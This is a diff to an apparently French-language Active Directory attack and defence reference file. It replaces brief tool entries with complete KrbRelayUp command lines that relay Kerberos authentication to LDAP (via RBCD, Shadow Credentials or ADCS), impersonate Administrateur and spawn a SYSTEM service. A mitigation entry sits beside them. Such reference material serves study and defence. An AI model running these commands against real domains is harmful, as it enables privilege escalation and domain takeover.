@@ -39,5 +39,6 @@ sections:
       - "**Parade** : correctif de mai 2022, LDAP signing et channel binding appliqués, WebDAV désactivé si inutile."
   - titre: Outils
     points:
-      - "`KrbRelayUp.exe relay -Domain domaine.local -CreateNewComputerAccount` puis `KrbRelayUp.exe spawn -Method RBCD -Domain ...`."
-      - "Variantes : relais vers ADCS (modèle vulnérable) ou vers LDAP sans signing."
+
+      - "`KrbRelayUp.exe relay -d domaine.lab -cn PC-ATTAQUANT$ -c -cp 'MotDePasse1!' -m rbcd` — relais de l'authentification Kerberos de la machine vers LDAP : `-c` crée le compte machine, `-m shadowcred` pour des Shadow Credentials, `-ca <CA> -cet <modèle>` pour ADCS."
+      - "`KrbRelayUp.exe spawn -d domaine.lab -cn PC-ATTAQUANT$ -cp 'MotDePasse1!' -i Administrateur` — S4U vers soi-même, puis service local en SYSTEM ; `KrbRelayUp.exe full -d domaine.lab -c` enchaîne relais et spawn."
